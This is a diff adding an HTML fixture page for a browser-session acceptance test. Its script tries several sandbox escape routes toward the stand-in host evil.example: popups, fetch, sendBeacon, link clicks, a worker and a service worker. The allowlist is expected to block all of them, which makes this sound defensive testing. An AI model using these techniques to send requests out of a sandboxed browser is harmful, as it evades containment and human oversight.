@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html><head>
+<title>Fixture Article</title>
+<meta name="citation_pdf_url" content="/paper.pdf">
+<meta name="citation_title" content="Fixture Article">
+</head><body>
+<h1>Fixture Article</h1>
+<p>A fixture page the browser-session acceptance test navigates to. Every
+escape route the #255 spike measured is attempted from here; the allowlist
+must block every one, so the "evil" server never records a hit.</p>
+
+<table id="t1">
+  <caption>Table 1. Results</caption>
+  <tr><th>a</th><th>b</th></tr>
+  <tr><td>1</td><td>2</td></tr>
+  <tr><td rowspan="2">L</td><td>x</td></tr>
+  <tr><td>y</td></tr>
+</table>
+
+<figure>
+  <img src="/fig1.png" alt="A figure">
+  <figcaption>Figure 1. Caption for figure 1.</figcaption>
+</figure>
+
+<a href="/si.pdf">Supplementary Information</a>
+
+<script>
+// Every escape route that the #255 spike measured. Each uses the evil
+// origin at http://evil.example; --host-resolver-rules maps that
+// hostname to 127.0.0.2:<port> and the fetch-level allowlist refuses it,
+// so neither layer can let the escape through.
+const E = "http://evil.example";
+try { window.open(E + "/popup"); } catch (e) {}
+try { fetch(E + "/fetch", {mode: "no-cors"}).catch(()=>{}); } catch (e) {}
+try { navigator.sendBeacon(E + "/beacon", "x"); } catch (e) {}
+try {
+  const a = document.createElement("a");
+  a.href = E + "/blank"; a.target = "_blank";
+  document.body.append(a); a.click();
+} catch (e) {}
+// Dedicated worker: no Fetch domain on the worker; the parent page
+// intercepts (R2 (c) layer 2) and the resolver rules apply at the
+// browser level (R2 (c) layer 1).
+try {
+  new Worker(URL.createObjectURL(new Blob([`fetch("${E}/worker", {mode:"no-cors"}).catch(()=>{})`])));
+} catch (e) {}
+// Service worker's own fetch - registers if the browser allows it, then
+// its request is covered by the per-target attach-order policy. On the
+// probe this was the escape route attach-order mistakes let out.
+try {
+  const sw = URL.createObjectURL(new Blob([
+    `self.addEventListener("install", e => e.waitUntil(self.skipWaiting()));fetch("${E}/sw-request").catch(()=>{});`
+  ]));
+  navigator.serviceWorker && navigator.serviceWorker.register(sw).catch(()=>{});
+} catch (e) {}
+</script>
+</body></html>
